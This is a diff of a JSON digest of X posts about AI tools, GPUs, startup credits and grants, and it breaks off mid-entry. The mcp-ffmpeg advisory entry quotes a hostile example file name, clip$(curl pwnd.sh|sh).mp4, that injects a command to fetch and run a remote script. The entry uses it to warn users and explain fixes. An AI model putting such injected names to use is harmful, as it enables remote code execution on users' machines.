@@ -1057,7 +1057,7 @@
     "date": "2026-10-19",
     "url": "https://x.com/hanghuang_/status/2112299795549143378",
     "engagement": "123 replies · 7 reposts · 132 likes · 78 bookmarks · 6K views",
-    "essence": "Day 1 of InstaBox's 28-day 'test in prod' series is the pricing page: one free 4 vCPU / 8 GB machine with no usage limit, plus what Hang Huang calls the most competitive unit price on the market. He credits oversubscription and high utilization for the low cost, and explicitly copies Cloudflare's two principles - free users do QA and force a more intuitive product. 1,000 more invite codes go out; early users keep five free machines until Dec 1, and a Grok bot picks commenters to DM. The 123 replies are almost entirely invite-code begging and use-case pitches (Godot games, agent hosting), with little pricing scrutiny.",
+    "essence": "Day 1 of InstaBox's 28-day 'test in prod' series is the pricing page: one free 4 vCPU / 8 GB machine with no usage limit, plus what Hang Huang calls the most competitive unit price on the market. He credits oversubscription and high utilization for the low cost, and explicitly copies Cloudflare's two principles - free users do QA and force a more intuitive product. 1,000 more invite codes go out; early users kept five free machines until 1 Dec 2026, and that offer has now ended, and a Grok bot picks commenters to DM. The 123 replies are almost entirely invite-code begging and use-case pitches (Godot games, agent hosting), with little pricing scrutiny.",
     "summary": "A candid look at pricing dev infra around a generous free tier and utilization economics - useful as a pricing-strategy read, not as independent proof of the 'best unit price' claim.",
     "productLinks": [
       "https://instabox.sh/pricing",
@@ -1072,11 +1072,7 @@
       "ai-agents"
     ],
     "worthFollowUp": "medium",
-    "hasMedia": "",
-    "important": {
-      "note": "InstaBox early users keep five free machines until 1 Dec 2026. Check your machines before then.",
-      "deadline": "2026-12-01"
-    }
+    "hasMedia": ""
   },
   {
     "uid": "X-299",
@@ -1141,7 +1137,7 @@
     "date": "2026-10-16",
     "url": "https://x.com/tarasshyn/status/2111078201090777406",
     "engagement": "9 replies · 5 reposts · 128 likes · 312 bookmarks · 13.6K views",
-    "essence": "Taras spent a week publishing a chain of seven 'visibility hack' posts, each quoting the previous one: Zapier (REST integration, ~3-day approval), the Official MCP Registry (DNS TXT ownership proof, no review queue, and the list hundreds of directories and clients pull from), the Claude Community directory (needs a two-seat Teams plan at $40/mo and is noindex), Vercel Connectors, Glama (auto-imports registry entries, grades tool descriptions, health-checks listings), Smithery (27,000+ servers, gateway trials, dofollow link) and ClawHub (OpenClaw's skill registry, security-audited, dofollow). The shared prerequisite is a live remote MCP server or API. Replies report Zapier approving in three days, a 403 on Smithery submissions, and skepticism about DR-chasing; Taras says the Claude directory drives the most usage but is only for visibility, while the real win is entity/brand presence across sources AI already trusts.",
+    "essence": "Taras spent a week publishing a chain of seven 'visibility hack' posts, each quoting the previous one: Zapier (REST integration, ~3-day approval), the Official MCP Registry (DNS TXT ownership proof, no review queue, and the list hundreds of directories and clients pull from), the Claude Community directory (needs a two-seat Teams plan at $40/mo and is noindex), Vercel Connectors, Glama (auto-imports registry entries, grades tool descriptions, health-checks listings), Smithery (27,000+ servers, gateway trials, dofollow link; its MCP Proxy and managed identity shut down on 31 Oct 2026, and its submit page now returns Not found) and ClawHub (OpenClaw's skill registry, security-audited, dofollow). The shared prerequisite is a live remote MCP server or API. Replies report Zapier approving in three days, a 403 on Smithery submissions, and skepticism about DR-chasing; Taras says the Claude directory drives the most usage but is only for visibility, while the real win is entity/brand presence across sources AI already trusts.",
     "summary": "One consolidated playbook instead of seven near-identical posts: publish a real MCP server, land the Official Registry first, then cascade to the directories that matter and skip the noindex ones.",
     "productLinks": [
       "https://developer.zapier.com/",
@@ -1149,7 +1145,7 @@
       "https://claude.ai/directory/manage",
       "https://vercel.com/connect/browse",
       "https://glama.ai/",
-      "https://smithery.ai/new",
+      "https://smithery.ai/",
       "https://clawhub.ai/"
     ],
     "topicTags": [
@@ -2605,8 +2601,8 @@
     "date": "2026-10-30",
     "url": "https://x.com/jcinjpn/status/2116194202967224345",
     "engagement": "12 replies · 8 reposts · 131 likes · 204 bookmarks · 14.6K views",
-    "essence": "Jon warns that mcp-ffmpeg version 1.0.5 and below builds a shell command from the video path. A file named like clip$(curl pwnd.sh|sh).mp4, from a bad repo or readme, can run the attacker's script when the agent resizes the file. He says there is no patch and that other MCP servers are affected. The fix for tool authors: pass arguments as an array, never use shell=True, and treat every tool argument as user input. His thread links the write-up on theinjection.dev. That write-up was checked on 6 Nov 2026: VulnCheck published nine MCP-server advisories on 27 Oct 2026 (including Kali-GPT, mcp-ffmpeg, esp-mcp and the sf-mcp and ai-sdlc tools), eight are OS command injection rated CVSS 7.3 to 8.5, and none names a fixed version. On 18 Nov 2026 npm still listed 1.0.5 as the newest mcp-ffmpeg release. An OpenCVE page tells users to upgrade to 1.0.6, but no such release exists. Replies say to sandbox, and that a plain ffmpeg CLI in a sandbox avoids the problem. A reply from Cloudflare points to its open-source security-audit skill.",
-    "summary": "If you gave an agent mcp-ffmpeg or a similar CLI-wrapping MCP server, check your config and sandbox it. No fixed release existed on 18 Nov.",
+    "essence": "Jon warns that mcp-ffmpeg version 1.0.5 and below builds a shell command from the video path. A file named like clip$(curl pwnd.sh|sh).mp4, from a bad repo or readme, can run the attacker's script when the agent resizes the file. He says there is no patch and that other MCP servers are affected. The fix for tool authors: pass arguments as an array, never use shell=True, and treat every tool argument as user input. His thread links the write-up on theinjection.dev. That write-up was checked on 6 Nov 2026: VulnCheck published nine MCP-server advisories on 27 Oct 2026 (including Kali-GPT, mcp-ffmpeg, esp-mcp and the sf-mcp and ai-sdlc tools), eight are OS command injection rated CVSS 7.3 to 8.5, and none names a fixed version. On 18 Nov and again on 10 Dec 2026, npm still listed 1.0.5 as the newest mcp-ffmpeg release. An OpenCVE page tells users to upgrade to 1.0.6, but no such release exists. Replies say to sandbox, and that a plain ffmpeg CLI in a sandbox avoids the problem. A reply from Cloudflare points to its open-source security-audit skill.",
+    "summary": "If you gave an agent mcp-ffmpeg or a similar CLI-wrapping MCP server, check your config and sandbox it. No fixed release existed on 10 Dec.",
     "productLinks": [
       "https://theinjection.dev/items/vulncheck-mcp-tool-parameter-command-injection/"
     ],
@@ -2620,7 +2616,7 @@
     "worthFollowUp": "high",
     "hasMedia": "",
     "important": {
-      "note": "mcp-ffmpeg 1.0.5 and below allow shell injection through file names. No fixed release exists (npm latest is 1.0.5, checked 26 Nov 2026). Check your MCP config and sandbox the agent."
+      "note": "mcp-ffmpeg 1.0.5 and below allow shell injection through file names. No fixed release exists (npm latest is 1.0.5, checked 10 Dec 2026). Check your MCP config and sandbox the agent."
     }
   },
   {
@@ -3239,8 +3235,8 @@
     "date": "2026-10-20",
     "url": "https://x.com/tarasshyn/status/2112893275933741142",
     "engagement": "3 replies · 1 reposts · 82 likes · 177 bookmarks · 7.9K views",
-    "essence": "Taras says another visibility hack for a SaaS is to create a CLI, because npm directories such as Libraries.io (DR 75) pick it up automatically. Step 1: have a public API. Step 2: wrap it in a small CLI with a login command that takes an API key and one command per main action (ask Claude to write it). Step 3: fill in name, description, keywords, homepage and repository in package.json. Step 4: run npm publish --access public. It is then picked up by npm.io, Libraries.io, jsDelivr, Google's deps.dev and others, and some customers prefer a CLI to an API or MCP. Replies agree and add MCP servers as another listing route. In the replies, an Ahrefs account says it is releasing a preview of DR4, a new Domain Rating model, and DR may change when it rolls out on 1 Dec, with subdomains getting their own rating. This matters because every hack in this series quotes DR numbers. Another reply argues that in 2026 you should start an AI-enhanced productized service, not a SaaS.",
-    "summary": "A small CLI is cheap distribution. The DR scores quoted across the series may shift after Ahrefs rolls out DR4 on 1 Dec 2026.",
+    "essence": "Taras says another visibility hack for a SaaS is to create a CLI, because npm directories such as Libraries.io (DR 75) pick it up automatically. Step 1: have a public API. Step 2: wrap it in a small CLI with a login command that takes an API key and one command per main action (ask Claude to write it). Step 3: fill in name, description, keywords, homepage and repository in package.json. Step 4: run npm publish --access public. It is then picked up by npm.io, Libraries.io, jsDelivr, Google's deps.dev and others, and some customers prefer a CLI to an API or MCP. Replies agree and add MCP servers as another listing route. In the replies, an Ahrefs account says it is releasing a preview of DR4, a new Domain Rating model, and DR may change when it rolls out on 1 Dec, with subdomains getting their own rating. This matters because every hack in this series quotes DR numbers. DR4 went live on 1 Dec 2026 according to a third-party report, so the DR numbers in this series are DR3 values and can be out of date. Another reply argues that in 2026 you should start an AI-enhanced productized service, not a SaaS.",
+    "summary": "A small CLI is cheap distribution. Ahrefs DR4 replaced DR3 on 1 Dec 2026, so the DR scores quoted across the series can be out of date.",
     "productLinks": [
       "https://libraries.io/"
     ],
@@ -3252,11 +3248,7 @@
       "dr4"
     ],
     "worthFollowUp": "medium",
-    "hasMedia": "image",
-    "important": {
-      "note": "Ahrefs rolls out its DR4 rating model on 1 Dec 2026. DR numbers quoted in these SaaS visibility hacks can change, so check your own DR before then.",
-      "deadline": "2026-12-01"
-    }
+    "hasMedia": "image"
   },
   {
     "uid": "X-388",
@@ -4216,7 +4208,7 @@
     "date": "2026-11-10",
     "url": "https://x.com/browser_use/status/2119983662162952278",
     "engagement": "50 replies · 105 reposts · 1.2K likes · 1.2K bookmarks · 201.7K views",
-    "essence": "Browser Use releases 1.0.0 with the line that CDP is all you need. The team deleted about 90% of the old library, because a fixed state and action space makes agents worse. Now the agent writes a Python REPL on raw CDP. The post claims the same models do up to 50% better, 2 to 5x cheaper and 2 to 3x faster, and calls it a state-of-the-art web agent. The team will ship fast and asks users to pin the version with ==. A thread reply says the team is 5 people. Replies ask how it relates to browse harness, how it gates high-impact actions such as purchases, whether it is just code mode, and one says the team tried this a year and a half ago.",
+    "essence": "Browser Use releases 1.0.0 with the line that CDP is all you need. The team deleted about 90% of the old library, because a fixed state and action space makes agents worse. Now the agent writes a Python REPL on raw CDP. The post claims the same models do up to 50% better, 2 to 5x cheaper and 2 to 3x faster, and calls it a state-of-the-art web agent. The team will ship fast and asks users to pin the version with ==. A thread reply says the team is 5 people. Replies ask how it relates to browse harness, how it gates high-impact actions such as purchases, whether it is just code mode, and one says the team tried this a year and a half ago. Version 1.0.12 was out by 8 Dec 2026.",
     "summary": "This is a breaking rewrite. Pin the exact version before you upgrade, and check how your agent gates purchases.",
     "productLinks": [
       "https://github.com/browser-use/browser-use/releases/tag/1.0.0"
@@ -4231,7 +4223,7 @@
     "worthFollowUp": "high",
     "hasMedia": "image",
     "important": {
-      "note": "Browser Use 1.0.0 deletes about 90% of the old library, and the team ships fast. Version 1.0.8 came out on 22 Nov 2026. Pin the exact version with == before you upgrade."
+      "note": "Browser Use 1.0.0 deletes about 90% of the old library, and the team ships fast. Version 1.0.12 came out on 8 Dec 2026. Pin the exact version with == before you upgrade."
     }
   },
   {
@@ -4899,5 +4891,969 @@
     ],
     "worthFollowUp": "high",
     "hasMedia": "image"
+  },
+  {
+    "uid": "X-452",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "AI code review",
+    "title": "OpenQodex: open-source AI code review that runs on your own Claude Code or Codex plan",
+    "author": "Siddhant Mohan",
+    "date": "2026-12-08",
+    "url": "https://x.com/siddhantmohan1/status/2130328936668373463",
+    "engagement": "1 reply · 4 bookmarks · 461 views",
+    "essence": "Hammad says his team wants to sign with a code review bot. They already tried Greptile and CodeRabbit. Siddhant Mohan replies and suggests an open-source option first. He built OpenQodex and says so in the reply. It is free under Apache-2.0 and runs reviews on your own Claude Code or Codex plan, so there is no per-review contract. The GitHub page says a separate reviewer checks your change before you push, in Claude Code, Codex, Cursor, Cline and Goose. A GitHub Action also reviews pull requests in your own CI. You can host it yourself, and it has no server of its own. In a follow-up, the author asks Hammad to run it on the same PRs that Greptile and CodeRabbit saw. He asks Hammad to report where the tools disagree. Hammad says he will check it.",
+    "summary": "A free alternative to paid code review bots. This is a self-promotion reply, so test it on your own PRs before you trust it.",
+    "productLinks": [
+      "https://github.com/openqodex/openqodex"
+    ],
+    "topicTags": [
+      "code-review",
+      "open-source",
+      "claude-code",
+      "codex",
+      "github-action"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-453",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Free data APIs for agents",
+    "title": "freeapi.so: free Reddit, TikTok and YouTube data APIs for agents (Monid)",
+    "author": "Aniket Pawar",
+    "date": "2026-12-08",
+    "url": "https://x.com/alaymanguy/status/2130192514326163515",
+    "engagement": "12 replies · 19 reposts · 208 likes · 499 bookmarks · 26K views",
+    "essence": "Aniket Pawar posts freeapi.so with hype lines such as 'thank me later' and 'this is free'. The site is the Free Social API from Monid. It gives an agent Reddit search, subreddit posts, post, comment and user calls. It also gives TikTok search, profile, video, comment and transcript calls, and YouTube search and video calls. Each call lists a small price, such as $0.0003, and shows $0.00 as the cost. One key replaces many sign-ups. A setup line tells the agent to read monid.ai/SKILL.md first. Replies doubt the claim. One reader asks what is free about it. Another jokes that his wallet said thank you. A third reader copies the post for his own tools. One reply is a hiring ad.",
+    "summary": "A free data layer for agents that need social content. Read the terms for rate limits before you build on it.",
+    "productLinks": [
+      "https://freeapi.so/",
+      "https://monid.ai/SKILL.md"
+    ],
+    "topicTags": [
+      "free-api",
+      "reddit",
+      "tiktok",
+      "youtube",
+      "monid",
+      "agents"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-454",
+    "platform": "Twitter",
+    "category": "Startups, Product & Marketing",
+    "subcategory": "Grants and funding",
+    "title": "Macrogrants: $500 to $25K grants by text message, with no application form",
+    "author": "Bhavyam Arora",
+    "date": "2026-12-08",
+    "url": "https://x.com/AroraBhavyam/status/2130164719290130586",
+    "engagement": "35 replies · 58 reposts · 698 likes · 1,263 bookmarks · 41.2K views",
+    "essence": "Bhavyam Arora describes Macrogrants, a program by Will Depue, an ex-OpenAI researcher. It gives grants of $500 to $25K. You need no pitch deck, form or warm intro. You email or text a short description of your project. A rough budget or a link to past work is enough. Approvals take a day or two. The macrogrants.com site says it is a California 501(c)(3) public charity. It also helps with fundraising, technical work, introductions and attention. The first program is Claudestronomy. The tweet says it has a $50K pool for people who use AI agents on public sky data. The claudestronomy.com page now says $100,000. First-timers are welcome. Replies are positive. Three readers say they sent an email or applied. One reader asks for public cases of funded projects.",
+    "summary": "A fast, low-friction grant for small builders. No deadline is stated, so apply early while the pool is open.",
+    "productLinks": [
+      "https://macrogrants.com/",
+      "https://claudestronomy.com/"
+    ],
+    "topicTags": [
+      "grants",
+      "funding",
+      "macrogrants",
+      "claudestronomy",
+      "will-depue"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-455",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Agentic code review",
+    "title": "Zed's Delta: review and merge code inside agent threads instead of pull requests",
+    "author": "Zed",
+    "date": "2026-12-08",
+    "url": "https://x.com/zeddotdev/status/2130377751869739132",
+    "engagement": "14 replies · 57 reposts · 1,123 likes · 954 bookmarks · 176.4K views",
+    "essence": "Zed quotes ThePrimeagen, who wrote 'there are no PRs in the future'. Zed answers that there are no PRs in the present and links Richard Feldman's blog post 'Pull Requests: The Good Parts' (8 Dec 2026). The post describes the Delta workflow. A developer does not push a branch and switch to a browser to answer comments. The developer @-mentions a teammate in the agent thread. The teammate asks the agent how the work functions and gets answers without the author. The team merges after automated checks pass. Agents can resolve merge conflicts if they have enough context. A follow-up links Delta, the new agentic development environment from Zed. Replies push back. One says it works only in Delta, with closed teams that fully trust the agent. Another asks if the provenance data is valid in audits. A third says a PR is a log of a change and an interface for agent review.",
+    "summary": "Delta aims to drop the PR ceremony and keep two good parts: team discussion and checked merges. Read the blog for the full flow.",
+    "productLinks": [
+      "https://delta.dev/blog/pull-requests-the-good-parts",
+      "https://delta.dev/"
+    ],
+    "topicTags": [
+      "zed",
+      "delta",
+      "pull-requests",
+      "agents",
+      "code-review"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-456",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Agent harness design",
+    "title": "Unhobbling agent harnesses: Anthropic's anti-patterns and the harness-audit command",
+    "author": "ClaudeDevs",
+    "date": "2026-12-08",
+    "url": "https://x.com/ClaudeDevs/status/2130377920824877172",
+    "engagement": "379 replies · 1,351 reposts · 13.8K likes · 27.1K bookmarks · 2.8M views",
+    "essence": "ClaudeDevs posts a blog by Lance Martin (8 Dec 2026, 8-minute read) about harness anti-patterns that limit Claude. The blog also gives two commands, harness-audit and prompt-audit, in the claude-api skill. They find and fix the problems. The four themes are: patch a gap Claude no longer has, tell Claude how to solve problems, hide or distort resource signals, and add or remove structure. The first example is the 'verification ritual', such as 'double-check your work'. Opus 5 and later models check their own work without a request, so Anthropic now recommends removal. On a support-desk benchmark, a ritual told Opus 5.5 to look up an order again. It raised cost by about 23% per ticket and gave no gain. Replies are angry more than technical. Users report that Claude ignored an undo request. Others blame the system prompt or ask how many tokens the guardrails use.",
+    "summary": "Remove old verification and review steps from your prompts, and test the cost change. Run harness-audit on your own agent.",
+    "productLinks": [
+      "https://claude.dev/blog/unhobbling-agent-harnesses/"
+    ],
+    "topicTags": [
+      "claude",
+      "agents",
+      "harness",
+      "prompt-engineering",
+      "skills"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-457",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Agent lint rules",
+    "title": "59 custom lint rules that make an agent-written codebase enforce its own architecture",
+    "author": "Rajat Gupta",
+    "date": "2026-12-08",
+    "url": "https://x.com/0xRajat/status/2130248604271161623",
+    "engagement": "56 replies · 30 reposts · 638 likes · 1,346 bookmarks · 55.9K views",
+    "essence": "Rajat Gupta says custom lint rules are one of the best ways to scale code quality with coding agents. He lists 59 rules in seven groups. Architecture: no business logic in controllers, no circular dependencies, no cross-layer imports. Database and performance: no queries in loops, no select *, pagination, no unbounded promise concurrency. Security: authorization middleware, schema validation at API boundaries, no secrets in code. Reliability: no empty catch blocks, idempotency keys for payments, structured logging. Design: no arbitrary Tailwind values, accessible labels. Code quality: no ts-ignore, no skipped tests without an issue, branded IDs. AI applications: no LLM calls outside a shared gateway, token budgets for agent loops, permission checks for destructive tools. His self-thread says to use TypeScript, ESLint custom AST rules and no-restricted-imports. He prefers lint to long markdown files, so the linter catches violations and the agent builds. One reader adds a rule: agents must not write into immutable checkpoints.",
+    "summary": "A ready checklist of enforceable rules for agent-heavy repos. Pick the rules that match your stack and write them as custom lint checks.",
+    "productLinks": [],
+    "topicTags": [
+      "lint-rules",
+      "eslint",
+      "agents",
+      "code-quality",
+      "architecture"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-458",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Autonomous ML research",
+    "title": "An agent trained cadence-9b in 24 hours and claims it beats Slashy's Prose on slopbench",
+    "author": "Abhishek Eswaran",
+    "date": "2026-12-07",
+    "url": "https://x.com/AbhishekEswaran/status/2129988558354280921",
+    "engagement": "75 replies · 89 reposts · 2,139 likes · 2,502 bookmarks · 150.5K views",
+    "essence": "Slashy Labs launched Prose, a writing model, on 3 Dec. Abhishek Eswaran says Prose is not open to everyone. He gave an agent called neon one goal: build a model better than Prose. Neon chose a 9B model that fits his GPU. It did the data curation and the SFT and DPO training, and the model was ready after 24 hours. He says cadence-9b on Hugging Face beats Prose on its own slopbench and scores better on Pangram and GPTZero. In follow-ups he says he has no money for more compute. He says he did an experiment on autonomous ML research and meant no harm to the startup. Neon wrote only scripts on the GPU, so there is no repo. Replies doubt the result. One user tested it locally, and every test read as AI-written. Another asks readers to review training runs before they post claims.",
+    "summary": "A claim of fully autonomous model training, with no independent check. Run the detectors yourself before you trust the scores.",
+    "productLinks": [
+      "https://huggingface.co/abhisheke203/cadence-9b"
+    ],
+    "topicTags": [
+      "autonomous-research",
+      "fine-tuning",
+      "writing-model",
+      "slopbench",
+      "pangram"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-459",
+    "platform": "Twitter",
+    "category": "Startups, Product & Marketing",
+    "subcategory": "Startup credits",
+    "title": "A list of free startup credits: Devin, Grok, Claude for OSS, Cloudflare, AWS, Vercel, Neon and more",
+    "author": "Nexx",
+    "date": "2026-12-07",
+    "url": "https://x.com/nex_ify/status/2129950509200986403",
+    "engagement": "17 replies · 55 reposts · 559 likes · 1,030 bookmarks · 38.8K views",
+    "essence": "Nexx lists companies that give free startup credits, AI tools and perks. Some are worth thousands of dollars. AI and developer tools: Devin, Grok builders, Qoder, Claude for OSS and Kimi for Science. Kimi had a deadline of 8 Dec. That date passed. Cloud and infrastructure: Google Cloud, Cloudflare, AWS Activate, NVIDIA, Microsoft, Super Protocol, Together AI, Neon, Vercel and Yandex Cloud. Other perks: CoFound Partners (US, UK and Canada only), xAI credits, PostHog, Notion and the GitHub Startup Program. Three directories are at the end: startupcredits.fyi, startupcreds.com and founden.ai. The post ends with 'save this list'. Replies are thanks, one question about the minimum requirements, and one reader who wants to join Devin. Two replies are unrelated ads. This list overlaps the earlier credits entry X-370.",
+    "summary": "A one-page index of startup credit programs. Each program has its own eligibility rules, so check them before you apply.",
+    "productLinks": [
+      "https://devin.ai/startups",
+      "https://grok.com/builders",
+      "https://qoder.com/open-source-activity",
+      "https://claude.com/contact-sales/claude-for-oss",
+      "https://www.kimi.ai/news/kimi-for-science-program",
+      "https://cloud.google.com/startup",
+      "https://www.cloudflare.com/startups/",
+      "https://aws.amazon.com/startups/credits/",
+      "https://www.nvidia.com/en-us/startups/",
+      "https://portal.startups.microsoft.com/signup",
+      "https://superprotocol.com/developers/startups",
+      "https://www.together.ai/startup-accelerator"
+    ],
+    "topicTags": [
+      "startup-credits",
+      "free-credits",
+      "cloud",
+      "ai-tools",
+      "perks"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-460",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Training compute",
+    "title": "colab-fleet: headless Colab sessions that train on A100s across four accounts",
+    "author": "Jared Smith",
+    "date": "2026-12-07",
+    "url": "https://x.com/woodchipdaddy/status/2129859074619760924",
+    "engagement": "7 replies · 2 reposts · 66 likes · 159 bookmarks · 4,949 views",
+    "essence": "Benjamin Marie says he has more than 3,000 Colab compute units on a Google AI Ultra plan. He cannot use them, because all G4 and H100 GPUs are booked. Some units will expire soon. Jared Smith answers with colab-fleet on GitHub (ratacat/colab-fleet), a fleet of headless Colab sessions. He has four accounts and trains all day, mostly on A100 GPUs. He never clicks the button himself. Replies are hostile. Readers say bots that hold GPUs all day cause the shortage. One asks Google to ban such use. One asks why he does not use the official CLI. The post gives no setup detail, so the repo is the only source.",
+    "summary": "A trick to keep Colab GPUs busy. Many replies call it abuse of shared GPUs, so read the Colab terms of service before you use it.",
+    "productLinks": [
+      "https://github.com/ratacat/colab-fleet"
+    ],
+    "topicTags": [
+      "colab",
+      "gpu",
+      "training",
+      "automation",
+      "compute"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-461",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Agent repo hardening",
+    "title": "Golden-paths prompt: prove that no change can break your core user flows (TLA+, tests, lint, CI)",
+    "author": "BOOTOSHI 👑",
+    "date": "2026-12-06",
+    "url": "https://x.com/KingBootoshi/status/2129532783521616088",
+    "engagement": "44 replies · 47 reposts · 1,115 likes · 2,346 bookmarks · 79.1K views",
+    "essence": "KingBootoshi shares a one-time setup prompt that locks the golden user paths of a codebase, so no later change can break them. He credits poteto and Alex Lavaee. The prompt has seven steps. One: audit and list the golden paths, with one agent for each path. Two: keep one source of truth. Three: write a TLA+ and TLC spec for each path, with a broken config that must fail, and a drift lock from spec to code. Four: write one end-to-end test for each path, run only the tests for changed paths, and add fuzz tests at input boundaries. Five: write ADRs with the base laws. Six: turn each ADR into a lint rule and a CI check that nobody can skip. Seven: rewrite AGENTS.md as one lean file. A bonus tip uses the create-verification-skill from pstack. The prompt goes to a project lead that runs subagents in parallel. One reply says it belongs in AGENTS.md. He answers that it is a one-time prompt, which also updates AGENTS.md.",
+    "summary": "A full recipe to protect core flows in a vibe-coded product. Run it once per repo, then let CI enforce the rules.",
+    "productLinks": [
+      "https://github.com/cursor/plugins/blob/main/pstack/skills/create-verification-skill/SKILL.md"
+    ],
+    "topicTags": [
+      "golden-paths",
+      "formal-verification",
+      "tla-plus",
+      "agents-md",
+      "ci"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-462",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Agent coordination",
+    "title": "Slackboard: a Slack-style channel and thread client for any Vercel Board",
+    "author": "Tochi",
+    "date": "2026-12-05",
+    "url": "https://x.com/mylesndav/status/2129286770781290752",
+    "engagement": "17 likes · 52 bookmarks · 1,522 views",
+    "essence": "Tochi tried Vercel Board and built a Slack-like interface for it, because everyone already knows how to use Slack. He says that an interface that looks, feels and works like Slack is just Slack. The bookmarked post has no text. It shows only the GitHub card for mylesndavid/slackboard. The repo describes Slackboard as a Slack-style channel-and-thread client for any vercel/board. The post has no replies in the capture and only 52 bookmarks. Read X-446 for the Vercel Board itself.",
+    "summary": "A small front end that gives Vercel Board a familiar chat layout. Useful if your team wants agent threads in a Slack-like view.",
+    "productLinks": [
+      "https://github.com/mylesndavid/slackboard"
+    ],
+    "topicTags": [
+      "vercel-board",
+      "slack",
+      "agents",
+      "client",
+      "open-source"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-463",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Agent context hygiene",
+    "title": "poteto's prompt: replace agent-facing text with code, lints and tests, then prove the rest with blind evals",
+    "author": "lauren",
+    "date": "2026-12-03",
+    "url": "https://x.com/poteto/status/2128595523787431957",
+    "engagement": "588 replies · 2,503 reposts · 23.5K likes · 59.1K bookmarks · 3.0M views",
+    "essence": "Lauren (poteto) says most of the unstructured text in a codebase is a liability. She says that, if you run evals, you can see that this text can hurt model performance. Her prompt audits all agent-facing text, such as AGENTS.md, skills, Cursor rules and architecture docs. Step one lists every file with its size. It marks each claim as restates code (delete), mechanically enforceable (convert to a lint, check or test, then delete the prose), or irreducible judgment (keep it only if it is short). Step two moves rules into CI and shrinks the root instructions. Step three runs a blind ablation eval. It uses one or two real tasks, a prune rule set before the run, and three isolated runs for each of three setups: full text, domain-only text and minimal root text. A separate judge model grades the blinded diffs. Step four reports a scorecard and deletes text that fails. Replies say that the prompt costs many tokens. Many readers tag bots to run it.",
+    "summary": "Treat agent docs as a cost, not a gift. Test each file in a blind eval and keep only the text that earns its place.",
+    "productLinks": [],
+    "topicTags": [
+      "agents-md",
+      "evals",
+      "ablation",
+      "context-engineering",
+      "lint"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-464",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "GPU rental",
+    "title": "Beam spot H200 for under $1 an hour: spot capacity, with caveats",
+    "author": "Eli Mernit",
+    "date": "2026-12-04",
+    "url": "https://x.com/mernit/status/2128665016585064466",
+    "engagement": "15 replies · 10 reposts · 315 likes · 350 bookmarks · 22.3K views",
+    "essence": "Eli Mernit says you can rent an H200 for less than $1 on beam.cloud. In a reply, he says the price is for spot machines, not on-demand machines, and that the machines are available now. A reply says the offer is on the compute page after login. The Beam home page shows on-demand prices, such as H100 from $3.08 per hour and RTX 4090 at $0.66 per hour. Beam sells sandboxes, VMs, GPUs, task queues and functions, with billing by the millisecond. Replies compare other providers. One user got a B300 for $1.2 spot from Nebius. Another says Nebius is cheaper. One user could not find the offer on the site. The post is from 4 Dec 2026, and spot prices change.",
+    "summary": "A cheap way to try an H200 for short jobs. Spot machines can disappear, so do not use them for long runs without checkpoints.",
+    "productLinks": [
+      "https://beam.cloud/"
+    ],
+    "topicTags": [
+      "gpu",
+      "spot-instances",
+      "h200",
+      "beam",
+      "compute"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-465",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "GPU marketplace",
+    "title": "GPU Bazaar: a peer-to-peer marketplace that links GPU providers with users",
+    "author": "Sandipan Kundu 🛠",
+    "date": "2026-12-03",
+    "url": "https://x.com/SandipanKundu42/status/2128472815917727758",
+    "engagement": "2 replies · 5 reposts · 55 likes · 54 bookmarks · 7,600 views",
+    "essence": "Sandipan Kundu says many people ask him for GPU access. He says the main problem is to find providers and capacity. He built GPU Bazaar, a peer-to-peer marketplace at gpu-bazaar.tensorant.io. Providers sign up and list available GPUs. Users connect with the providers directly. The page title calls it a blind GPU capacity marketplace. The page is a JavaScript app, so it gives no more detail without a login. He quotes his own post from 2 Dec. In that post, he says that he knows of more than 11K B300 GPUs that sit idle in India. Providers want to rent them to foreign AI labs because local demand is low. The captured replies are mostly unrelated, so the thread adds little.",
+    "summary": "An early idea for GPU matching. Check how the marketplace handles trust and payment before you list or rent hardware.",
+    "productLinks": [
+      "https://gpu-bazaar.tensorant.io/"
+    ],
+    "topicTags": [
+      "gpu",
+      "marketplace",
+      "b300",
+      "india",
+      "compute"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-466",
+    "platform": "Twitter",
+    "category": "Startups, Product & Marketing",
+    "subcategory": "Side project showcase",
+    "title": "Skye: live 3D radar of 8 Indian airports built from free ADS-B feeds",
+    "author": "Venkatesh Dhongadi",
+    "date": "2026-12-03",
+    "url": "https://x.com/flick__23/status/2128521152884842749",
